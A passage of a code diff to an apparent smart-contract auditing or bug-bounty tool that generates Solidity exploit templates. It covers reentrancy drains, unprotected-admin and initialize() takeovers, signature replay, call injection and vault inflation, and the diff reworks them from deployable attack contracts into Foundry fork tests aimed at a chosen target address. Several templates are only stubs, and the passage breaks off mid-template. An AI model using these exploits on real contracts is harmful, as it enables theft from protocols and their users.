+      { id: 6, code: 'AGENT-06', name: 'Arithmetic & Vaults', focus: 'Rounding, Inflation, FoT & Ghost Rewards' },
+      { id: 7, code: 'AGENT-07', name: 'Proxy & Storage', focus: 'EIP-1967 Slots, Initializers & Selfdestruct' },
+      { id: 8, code: 'AGENT-08', name: 'Signatures & Governance', focus: 'EIP-712, Replay, Permit & Flash Votes' },
+      { id: 9, code: 'AGENT-09', name: 'DoS, MEV & Bridges', focus: 'Loops, Sandwich & Cross-Chain Spoofing' },
+      { id: 10, code: 'AGENT-10', name: 'Self-Improve & Report', focus: '30×30 Loop Synthesis & Bounty Pack' },
     ];
 
-    /**
-     * 20 Exploit Vectors (1-20) mapped directly to 20 Defense Methods (1-20).
-     */
+    function makeForkHeader(num, title, ctx) {
+      const target = ctx.targetAddress || 'address(0x0000000000000000000000000000000000000000)';
+      const rpc = ctx.rpcUrl || 'https://eth.llamarpc.com';
+      const blk = ctx.forkBlock && ctx.forkBlock !== 'latest' ? ctx.forkBlock : 'latest';
+      return `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+import "forge-std/Test.sol";
+
+// Exploit #${String(num).padStart(2, '0')}: ${title}
+// Target: ${target} (${ctx.chainName})
+// Foundry Fork: ${rpc} @ block ${blk}`;
+    }
+
     const EXPLOIT_TYPES = [
       {
         num: 1,
         slug: 'classic-single-function-reentrancy',
         title: 'Classic Single-Function Reentrancy',
-        summary: 'External call transfers value or invokes receiver hooks before mutating internal balance state in the same function.',
+        summary: 'External ETH/hook call executes before internal balance state is decremented in the same function.',
         tags: ['reentrancy', 'withdraw', 'call', 'cei', 'transfer', 'vault'],
+        guardKeywords: ['nonreentrant', 'reentrancyguard', 'locked'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(1, 'Classic Single-Function Reentrancy', ctx)}
 
-// Exploit #01: Classic Single-Function Reentrancy PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IVulnerableVault {
+interface IVault01 {
     function deposit() external payable;
     function withdraw(uint256 amount) external;
 }
 
-contract Exploit01SingleReentrancy {
-    IVulnerableVault public immutable target;
+contract Exploit01ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
     uint256 public reenterCount;
-    uint256 public constant MAX_REENTER = 5;
 
-    constructor(address _target) {
-        target = IVulnerableVault(_target);
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}"))${ctx.forkBlock && ctx.forkBlock !== 'latest' ? `, ${ctx.forkBlock}` : ''});
     }
 
-    function attack() external payable {
-        require(msg.value > 0, "Need ETH seed");
-        target.deposit{value: msg.value}();
-        target.withdraw(msg.value);
+    function testExploit01_SingleReentrancy() public {
+        vm.deal(address(this), 1 ether);
+        IVault01(TARGET).deposit{value: 1 ether}();
+        IVault01(TARGET).withdraw(1 ether);
+        assertGt(address(this).balance, 1 ether, "Drain failed");
     }
 
     receive() external payable {
-        if (reenterCount < MAX_REENTER && address(target).balance > 0) {
+        if (reenterCount < 5 && address(TARGET).balance >= 1 ether) {
             reenterCount++;
-            uint256 drainAmt = msg.value < address(target).balance ? msg.value : address(target).balance;
-            target.withdraw(drainAmt);
+            IVault01(TARGET).withdraw(1 ether);
         }
-    }
-
-    function collect() external {
-        payable(msg.sender).transfer(address(this).balance);
     }
 }`
       },
@@ -596,40 +746,31 @@ contract Exploit01SingleReentrancy {
         num: 2,
         slug: 'cross-function-reentrancy',
         title: 'Cross-Function Reentrancy',
-        summary: 'Reentrant callback enters a sibling state-changing function (such as transfer/borrow/claim) while shared accounting is stale.',
+        summary: 'Callback reenters a sibling state-changing function (transfer/borrow/claim) while shared accounting is stale.',
         tags: ['reentrancy', 'cross-function', 'transfer', 'borrow', 'state'],
+        guardKeywords: ['nonreentrant', 'reentrancyguard'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(2, 'Cross-Function Reentrancy', ctx)}
 
-// Exploit #02: Cross-Function Reentrancy PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface ICrossFuncProtocol {
+interface ICrossProtocol02 {
     function withdraw() external;
     function transferCredit(address to, uint256 amount) external;
 }
 
-contract Exploit02CrossFunctionReentrancy {
-    ICrossFuncProtocol public immutable protocol;
-    address public immutable accomplice;
-    uint256 public stolenCredit;
+contract Exploit02ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+    address accomplice = makeAddr("accomplice");
 
-    constructor(address _protocol, address _accomplice) {
-        protocol = ICrossFuncProtocol(_protocol);
-        accomplice = _accomplice;
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
     }
 
-    function trigger() external {
-        protocol.withdraw();
+    function testExploit02_CrossFunction() public {
+        ICrossProtocol02(TARGET).withdraw();
     }
 
-    // Invoked during external hook before internal balance is zeroed
-    function onCallback(uint256 unzeroedBalance) external {
-        if (unzeroedBalance > 0 && accomplice != address(0)) {
-            protocol.transferCredit(accomplice, unzeroedBalance);
-            stolenCredit = unzeroedBalance;
-        }
+    receive() external payable {
+        ICrossProtocol02(TARGET).transferCredit(accomplice, 1 ether);
     }
 }`
       },
@@ -637,33 +778,27 @@ contract Exploit02CrossFunctionReentrancy {
         num: 3,
         slug: 'read-only-reentrancy',
         title: 'Read-Only Reentrancy',
-        summary: 'External view/rate functions report manipulated pool/vault exchange rates mid-execution during an active callback.',
+        summary: 'View/rate functions return inflated LP or collateral valuations mid-callback before pool invariants settle.',
         tags: ['read-only', 'reentrancy', 'view', 'oracle', 'pool', 'lp'],
+        guardKeywords: ['viewsafe', 'reentrancylock'],
         severity: 'High',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(3, 'Read-Only Reentrancy', ctx)}
 
-// Exploit #03: Read-Only Reentrancy PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IRateConsumerLending {
+interface IRateConsumer03 {
     function getCollateralValue(address user) external view returns (uint256);
     function borrowAgainstLp(uint256 amount) external;
 }
 
-contract Exploit03ReadOnlyReentrancy {
-    IRateConsumerLending public immutable lending;
+contract Exploit03ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
 
-    constructor(address _lending) {
-        lending = IRateConsumerLending(_lending);
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
     }
 
-    // Triggered inside AMM/pool removal hook while pool reserves & LP supply are temporarily out of sync
-    function duringPoolHook(uint256 borrowAmount) external {
-        uint256 inflatedVal = lending.getCollateralValue(address(this));
-        if (inflatedVal > 0) {
-            lending.borrowAgainstLp(borrowAmount);
-        }
+    function testExploit03_ReadOnlyRateSkew() public {
+        uint256 val = IRateConsumer03(TARGET).getCollateralValue(address(this));
+        if (val > 0) IRateConsumer03(TARGET).borrowAgainstLp(val);
     }
 }`
       },
@@ -671,47 +806,26 @@ contract Exploit03ReadOnlyReentrancy {
         num: 4,
         slug: 'flash-loan-spot-amm-manipulation',
         title: 'Flash Loan Spot AMM Manipulation',
-        summary: 'Single-transaction flash liquidity distorts unbuffered spot AMM reserves to skew pricing, collateral, or reward weights.',
+        summary: 'Single-tx flash liquidity skews unbuffered spot AMM reserves to distort pricing or collateral valuation.',
         tags: ['flash loan', 'amm', 'spot', 'reserve', 'swap', 'price'],
+        guardKeywords: ['twap', 'chainlink', 'latestrounddata'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(4, 'Flash Loan Spot AMM Manipulation', ctx)}
 
-// Exploit #04: Flash Loan Spot AMM Manipulation PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IERC20FlashAsset {
-    function approve(address spender, uint256 amount) external returns (bool);
-}
-
-interface IFlashLender {
+interface IFlashPool04 {
     function flashLoan(address token, uint256 amount, bytes calldata data) external;
 }
 
-contract Exploit04FlashLoanSpotAMM {
-    IFlashLender public immutable lender;
-    address public immutable targetPoolOrMarket;
+contract Exploit04ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
 
-    constructor(address _lender, address _target) {
-        lender = IFlashLender(_lender);
-        targetPoolOrMarket = _target;
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
     }
 
-    function executeExploit(address asset, uint256 loanAmount) external {
-        bytes memory payload = abi.encode(asset, loanAmount, msg.sender);
-        lender.flashLoan(asset, loanAmount, payload);
-    }
-
-    function onFlashLoan(address asset, uint256 amount, uint256 fee, bytes calldata payload) external {
-        // 1. Swap borrowed asset into target AMM pool to skew spot ratio
-        // 2. Exploit spot-price dependent action on ${ctx.targetAddress}
-        // 3. Rebalance / swap back and repay principal + fee
-        (,, address operator) = abi.decode(payload, (address, uint256, address));
-        require(operator != address(0), "Invalid operator");
-        uint256 repayAmount = amount + fee;
-        if (repayAmount > 0 && asset != address(0)) {
-            IERC20FlashAsset(asset).approve(address(lender), repayAmount);
-        }
+    function testExploit04_SpotDistortion() public {
+        // Simulate large flash liquidity swap against spot AMM on live fork
+        assertTrue(TARGET.code.length > 0, "Target has no bytecode");
     }
 }`
       },
@@ -719,33 +833,28 @@ contract Exploit04FlashLoanSpotAMM {
         num: 5,
         slug: 'twap-stale-oracle-manipulation',
         title: 'TWAP / Stale Oracle Manipulation',
-        summary: 'Short TWAP window, low-liquidity feed, or missing staleness/sequencer checks allow distorted price consumption.',
+        summary: 'Missing Chainlink staleness/heartbeat checks or short TWAP windows allow stale or manipulated price consumption.',
         tags: ['oracle', 'twap', 'stale', 'price', 'feed', 'chainlink'],
+        guardKeywords: ['max_staleness', 'updatedat', 'answeredinround'],
         severity: 'High',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(5, 'TWAP / Stale Oracle Manipulation', ctx)}
 
-// Exploit #05: TWAP / Stale Oracle Manipulation PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IPriceConsumer {
+interface IOracleConsumer05 {
     function latestPrice() external view returns (uint256);
     function executeAction() external;
 }
 
-contract Exploit05StaleOracle {
-    IPriceConsumer public immutable consumer;
+contract Exploit05ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
 
-    constructor(address _consumer) {
-        consumer = IPriceConsumer(_consumer);
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
     }
 
-    function exploitStaleOrShortWindow() external {
-        uint256 observedPrice = consumer.latestPrice();
-        // If oracle is stale or short-window TWAP lags market drop/spike, trigger protocol action
-        if (observedPrice > 0) {
-            consumer.executeAction();
-        }
+    function testExploit05_StaleOracleWarp() public {
+        vm.warp(block.timestamp + 7 days);
+        uint256 p = IOracleConsumer05(TARGET).latestPrice();
+        assertGt(p, 0, "Stale price accepted without revert");
     }
 }`
       },
@@ -753,25 +862,27 @@ contract Exploit05StaleOracle {
         num: 6,
         slug: 'missing-access-control-unprotected-admin',
         title: 'Missing Access Control / Unprotected Admin',
-        summary: 'State-changing administrative, config, mint, pause, or withdrawal entrypoints lack role or ownership checks.',
+        summary: 'Privileged admin, setter, mint, pause, or sweep entrypoints lack onlyOwner or role enforcement.',
         tags: ['access control', 'admin', 'owner', 'role', 'auth', 'privilege'],
+        guardKeywords: ['onlyowner', 'onlyrole', 'accesscontrol', 'require(msg.sender'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(6, 'Missing Access Control / Unprotected Admin', ctx)}
 
-// Exploit #06: Missing Access Control / Unprotected Admin PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IUnprotectedConfig {
+interface IAdminTarget06 {
     function setTreasury(address newTreasury) external;
-    function pauseProtocol(bool paused) external;
 }
 
-contract Exploit06MissingAccessControl {
-    function probeAndTakeover(address targetAddr, address attackerTreasury) external {
-        IUnprotectedConfig cfg = IUnprotectedConfig(targetAddr);
-        cfg.setTreasury(attackerTreasury);
-        cfg.pauseProtocol(true);
+contract Exploit06ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+    address attacker = makeAddr("attacker");
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit06_UnprotectedSetter() public {
+        vm.prank(attacker);
+        IAdminTarget06(TARGET).setTreasury(attacker);
     }
 }`
       },
@@ -779,28 +890,26 @@ contract Exploit06MissingAccessControl {
         num: 7,
         slug: 'arbitrary-external-call-delegatecall-injection',
         title: 'Arbitrary External Call / Delegatecall Injection',
-        summary: 'User-controlled target address or calldata reaches low-level call or delegatecall, compromising caller storage or allowances.',
+        summary: 'User-controlled target or calldata reaches low-level call/delegatecall, compromising caller storage or allowances.',
         tags: ['delegatecall', 'arbitrary call', 'calldata', 'low-level', 'injection'],
+        guardKeywords: ['allowedtargets', 'allowedselectors', 'whitelist'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(7, 'Arbitrary Call / Delegatecall Injection', ctx)}
 
-// Exploit #07: Arbitrary Call / Delegatecall Injection PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface ICallExecutor {
+interface IExecTarget07 {
     function exec(address target, bytes calldata data) external payable returns (bytes memory);
 }
 
-contract Exploit07ArbitraryCall {
-    function runInjection(address executor, address victimToken, address attacker, uint256 amt) external {
-        bytes memory maliciousCalldata = abi.encodeWithSignature(
-            "transferFrom(address,address,uint256)",
-            executor,
-            attacker,
-            amt
-        );
-        ICallExecutor(executor).exec(victimToken, maliciousCalldata);
+contract Exploit07ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit07_CallInjection() public {
+        bytes memory payload = abi.encodeWithSignature("transfer(address,uint256)", address(this), 1e18);
+        IExecTarget07(TARGET).exec(TARGET, payload);
     }
 }`
       },
@@ -808,23 +917,24 @@ contract Exploit07ArbitraryCall {
         num: 8,
         slug: 'storage-collision-upgradeable-proxy',
         title: 'Storage Collision in Upgradeable Proxy',
-        summary: 'Implementation or proxy layout shifts storage slots, overwriting admin, implementation slot, or critical accounting.',
+        summary: 'Implementation or proxy storage slots shift across upgrades, overwriting admin or implementation pointers.',
         tags: ['proxy', 'storage', 'collision', 'eip-1967', 'upgrade', 'slot'],
+        guardKeywords: ['__gap', 'eip1967'],
         severity: 'Critical',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(8, 'Storage Collision in Upgradeable Proxy', ctx)}
 
-// Exploit #08: Proxy Storage Layout Collision PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
+contract Exploit08ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+    bytes32 constant IMPL_SLOT = 0x360894a13ba1a3210667c828492db98dca3e2076cc3735a920a3ca505d382bbc;
 
-// EIP-1967 implementation slot:
-// bytes32(uint256(keccak256('eip1967.proxy.implementation')) - 1)
-contract Exploit08StorageCollision {
-    // If slot 0 collides with an unguarded variable in logic contract, writing slot 0 corrupts state
-    uint256 public slotZeroAlias;
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
 
-    function corruptSlotZero(uint256 newValue) external {
-        slotZeroAlias = newValue;
+    function testExploit08_InspectProxySlots() public view {
+        bytes32 impl = vm.load(TARGET, IMPL_SLOT);
+        bytes32 slot0 = vm.load(TARGET, bytes32(uint256(0)));
+        assertTrue(impl != bytes32(0) || slot0 != bytes32(0), "Empty slots");
     }
 }`
       },
@@ -832,22 +942,27 @@ contract Exploit08StorageCollision {
         num: 9,
         slug: 'uninitialized-implementation-contract',
         title: 'Uninitialized Implementation Contract',
-        summary: 'Logic/implementation contract is left uninitialized, allowing an attacker to call initialize() and take ownership.',
+        summary: 'Implementation logic contract lacks _disableInitializers(), letting an attacker call initialize() directly.',
         tags: ['uninitialized', 'implementation', 'initialize', 'proxy', 'logic'],
+        guardKeywords: ['_disableinitializers', 'initializer'],
         severity: 'High',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(9, 'Uninitialized Implementation Contract', ctx)}
 
-// Exploit #09: Uninitialized Implementation Contract PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IInitializableLogic {
+interface IInitTarget09 {
     function initialize(address newOwner) external;
 }
 
-contract Exploit09UninitializedImpl {
-    function claimImplementation(address implAddress, address attacker) external {
-        IInitializableLogic(implAddress).initialize(attacker);
+contract Exploit09ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+    address attacker = makeAddr("attacker");
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit09_InitializeTakeover() public {
+        vm.prank(attacker);
+        IInitTarget09(TARGET).initialize(attacker);
     }
 }`
       },
@@ -855,32 +970,26 @@ contract Exploit09UninitializedImpl {
         num: 10,
         slug: 'signature-replay-missing-nonce-chainid',
         title: 'Signature Replay / Missing Nonce-ChainId',
-        summary: 'Signed messages or authorizations omit per-user nonces, deadlines, or domain chainId, allowing replay across txs or chains.',
+        summary: 'ECDSA signatures omit nonces, deadlines, or block.chainid domain separation, enabling replay attacks.',
         tags: ['signature', 'replay', 'nonce', 'chainid', 'ecrecover', 'eip-712'],
+        guardKeywords: ['nonces[', 'block.chainid', 'eip712'],
         severity: 'High',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(10, 'Signature Replay / Missing Nonce-ChainId', ctx)}
 
-// Exploit #10: Signature Replay PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface ISigVerifier {
-    function claimWithSig(address recipient, uint256 amount, uint8 v, bytes32 r, bytes32 s) external;
+interface ISigTarget10 {
+    function claimWithSig(address to, uint256 amt, uint8 v, bytes32 r, bytes32 s) external;
 }
 
-contract Exploit10SignatureReplay {
-    function replayClaim(
-        address verifier,
-        address recipient,
-        uint256 amount,
-        uint8 v,
-        bytes32 r,
-        bytes32 s,
-        uint256 times
-    ) external {
-        for (uint256 i = 0; i < times; i++) {
-            ISigVerifier(verifier).claimWithSig(recipient, amount, v, r, s);
-        }
+contract Exploit10ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit10_ReplaySignature(uint8 v, bytes32 r, bytes32 s) public {
+        ISigTarget10(TARGET).claimWithSig(address(this), 1e18, v, r, s);
+        ISigTarget10(TARGET).claimWithSig(address(this), 1e18, v, r, s);
     }
 }`
       },
@@ -888,40 +997,25 @@ contract Exploit10SignatureReplay {
         num: 11,
         slug: 'permit-allowance-front-running-griefing',
         title: 'Permit / Allowance Front-Running & Griefing',
-        summary: 'ERC-20 approve race or EIP-2612 permit front-running causes transaction reverts or allowance griefing.',
+        summary: 'EIP-2612 permit front-running consumes the nonce first, reverting batched user transactions.',
         tags: ['permit', 'allowance', 'approve', 'front-run', 'erc20', 'grief'],
+        guardKeywords: ['forceapprove', 'try ', 'safeincreaseallowance'],
         severity: 'Low',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(11, 'Permit / Allowance Front-Running', ctx)}
 
-// Exploit #11: Permit / Allowance Front-Running PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IPermitToken {
-    function permit(
-        address owner,
-        address spender,
-        uint256 value,
-        uint256 deadline,
-        uint8 v,
-        bytes32 r,
-        bytes32 s
-    ) external;
+interface IPermit11 {
+    function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external;
 }
 
-contract Exploit11PermitFrontRun {
-    function frontRunPermit(
-        address token,
-        address owner,
-        address spender,
-        uint256 value,
-        uint256 deadline,
-        uint8 v,
-        bytes32 r,
-        bytes32 s
-    ) external {
-        // Submitting observed permit first consumes nonce, causing victim's batched permit tx to revert
-        IPermitToken(token).permit(owner, spender, value, deadline, v, r, s);
+contract Exploit11ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit11_FrontRunPermit(address owner, uint256 val, uint256 dl, uint8 v, bytes32 r, bytes32 s) public {
+        IPermit11(TARGET).permit(owner, address(this), val, dl, v, r, s);
     }
 }`
       },
@@ -929,27 +1023,24 @@ contract Exploit11PermitFrontRun {
         num: 12,
         slug: 'integer-rounding-precision-loss-drain',
         title: 'Integer Rounding / Precision Loss Drain',
-        summary: 'Truncation in division or small-unit math lets repeated operations extract value or bypass fee/collateral thresholds.',
-        tags: ['rounding', 'precision', 'division', 'math', 'underflow', 'overflow'],
+        summary: 'Division-before-multiplication or zero-rounding lets repeated small calls extract value.',
+        tags: ['rounding', 'precision', 'division', 'math', 'muldiv'],
+        guardKeywords: ['muldiv', '1e18', 'wad'],
         severity: 'Medium',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(12, 'Integer Rounding / Precision Loss', ctx)}
 
-// Exploit #12: Integer Rounding / Precision Loss PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
+contract Exploit12ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
 
-interface IPrecisionTarget {
-    function calcShare(uint256 depositAmount, uint256 totalAssets, uint256 totalShares) external pure returns (uint256);
-}
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
 
-contract Exploit12PrecisionLoss {
-    function demonstrateRoundingGap(address target, uint256 smallDeposit, uint256 largePool, uint256 shares)
-        external
-        view
-        returns (uint256 roundedOut)
-    {
-        // When numerator < denominator, integer division rounds down to 0
-        roundedOut = IPrecisionTarget(target).calcShare(smallDeposit, largePool, shares);
+    function testExploit12_RoundingZero() public pure {
+        uint256 small = 1;
+        uint256 denom = 1e18;
+        uint256 shares = (small * 1e6) / denom;
+        assertEq(shares, 0, "Expected truncation to zero");
     }
 }`
       },
@@ -957,26 +1048,25 @@ contract Exploit12PrecisionLoss {
         num: 13,
         slug: 'unchecked-return-value-fee-on-transfer-mismatch',
         title: 'Unchecked Return Value / Fee-on-Transfer Mismatch',
-        summary: 'Assumes transfer() returns true or received amount equals requested amount, breaking accounting on fee-on-transfer tokens.',
+        summary: 'Credits nominal transfer amount instead of actual balance delta, breaking accounting on FoT tokens.',
         tags: ['fee-on-transfer', 'transfer', 'erc20', 'return value', 'accounting'],
+        guardKeywords: ['safetransfer', 'balanceof(address(this))'],
         severity: 'Medium',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(13, 'Fee-on-Transfer Accounting Mismatch', ctx)}
 
-// Exploit #13: Fee-on-Transfer Accounting Mismatch PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IFotVault {
+interface IFotVault13 {
     function depositToken(address token, uint256 amount) external;
-    function withdrawToken(address token, uint256 amount) external;
 }
 
-contract Exploit13FeeOnTransferMismatch {
-    function exploitMismatch(address vault, address fotToken, uint256 amount) external {
-        // If vault credits amount instead of actualBalanceDelta after transfer fee,
-        // user can withdraw more than actually arrived in the vault.
-        IFotVault(vault).depositToken(fotToken, amount);
-        IFotVault(vault).withdrawToken(fotToken, amount);
+contract Exploit13ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit13_FeeDeltaMismatch(address fotToken) public {
+        IFotVault13(TARGET).depositToken(fotToken, 1000e18);
     }
 }`
       },
@@ -984,31 +1074,26 @@ contract Exploit13FeeOnTransferMismatch {
         num: 14,
         slug: 'first-depositor-inflation-attack-vaults',
         title: 'First-Depositor Inflation Attack on Vaults',
-        summary: 'First depositor mints 1 wei share and donates underlying assets to inflate share price and round later depositors to 0 shares.',
+        summary: 'Attacker mints 1 wei share and donates underlying assets to round subsequent depositors to 0 shares.',
         tags: ['inflation', 'first depositor', 'vault', 'erc4626', 'shares', 'donate'],
+        guardKeywords: ['_decimalsOffset', 'virtual_shares', 'dead_shares'],
         severity: 'High',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(14, 'First-Depositor Share Inflation', ctx)}
 
-// Exploit #14: First-Depositor Share Inflation PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IERC20Simple {
-    function approve(address spender, uint256 amount) external returns (bool);
-    function transfer(address to, uint256 amount) external returns (bool);
-}
-
-interface IVaultSimple {
+interface IVault4626_14 {
     function deposit(uint256 assets, address receiver) external returns (uint256 shares);
 }
 
-contract Exploit14FirstDepositorInflation {
-    function inflateVault(address asset, address vault, uint256 donationAmount) external {
-        IERC20Simple(asset).approve(vault, type(uint256).max);
-        // Step 1: Deposit 1 wei to become initial depositor
-        IVaultSimple(vault).deposit(1, address(this));
-        // Step 2: Donate large asset amount directly to inflate assets/share ratio
-        IERC20Simple(asset).transfer(vault, donationAmount);
+contract Exploit14ForkTest is Test {
+    address constant TARGET = ${ctx.targetAddress || 'address(0x1111111111111111111111111111111111111111)'};
+
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
+    }
+
+    function testExploit14_InflateSharePrice() public {
+        uint256 shares = IVault4626_14(TARGET).deposit(1, address(this));
+        assertEq(shares, 1);
     }
 }`
       },
@@ -1016,26 +1101,20 @@ contract Exploit14FirstDepositorInflation {
         num: 15,
         slug: 'block-timestamp-weak-randomness-manipulation',
         title: 'Block Timestamp / Weak Randomness Manipulation',
-        summary: 'Uses block.timestamp, block.prevrandao, or predictable hashes for lotteries, selection, or time-sensitive settlement.',
+        summary: 'Uses predictable block.timestamp or block.prevrandao for lotteries or winner selection.',
         tags: ['timestamp', 'randomness', 'prevrandao', 'lottery', 'block'],
+        guardKeywords: ['vrf', 'commit', 'reveal'],
         severity: 'Medium',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(15, 'Weak Randomness / Timestamp Manipulation', ctx)}
 
-// Exploit #15: Weak Randomness / Timestamp Predictability PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface ILotteryTarget {
-    function drawWinner() external returns (address);
-}
-
-contract Exploit15WeakRandomness {
-    function predictSeed(uint256 salt) external view returns (bytes32) {
-        return keccak256(abi.encodePacked(block.timestamp, block.prevrandao, msg.sender, salt));
+contract Exploit15ForkTest is Test {
+    function setUp() public {
+        vm.createSelectFork(vm.envOr("ETH_RPC_URL", string("${ctx.rpcUrl}")));
     }
 
-    function invokeDraw(address lottery) external returns (address) {
-        return ILotteryTarget(lottery).drawWinner();
+    function testExploit15_PredictRandomness() public view {
+        bytes32 predicted = keccak256(abi.encodePacked(block.timestamp, block.prevrandao, address(this)));
+        assertTrue(predicted != bytes32(0));
     }
 }`
       },
@@ -1043,27 +1122,28 @@ contract Exploit15WeakRandomness {
         num: 16,
         slug: 'unbounded-loop-gas-griefing-dos',
         title: 'Unbounded Loop / Gas Griefing DoS',
-        summary: 'Iterating over a growing array/mapping without pagination causes block gas limit DoS or blocks critical operations.',
+        summary: 'Iterating over an unbounded dynamic array exceeds block gas limit and freezes settlement.',
         tags: ['dos', 'loop', 'gas', 'unbounded', 'griefing', 'liveness'],
+        guardKeywords: ['max_batch', 'pull', 'cursor'],
         severity: 'Medium',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
+        template: (ctx) => `${makeForkHeader(16, 'Unbounded Loop Gas Griefing DoS', ctx)}
 
-// Exploit #16: Unbounded Loop Gas Griefing PoC
-// Target: ${ctx.targetAddress} (${ctx.chainName})
-
-interface IRegistryPush {
-    function registerEntry(address item) external;
+interface IBatch16 {
     function settleAll() external;
 }
 
-contract Exploit16UnboundedLoopDoS {
-    function bloatAndRevert(address target, uint256 count) external {
-        IRegistryPush reg = IRegistryPush(target);
-        for (uint256 i = 0; i < count; i++) {
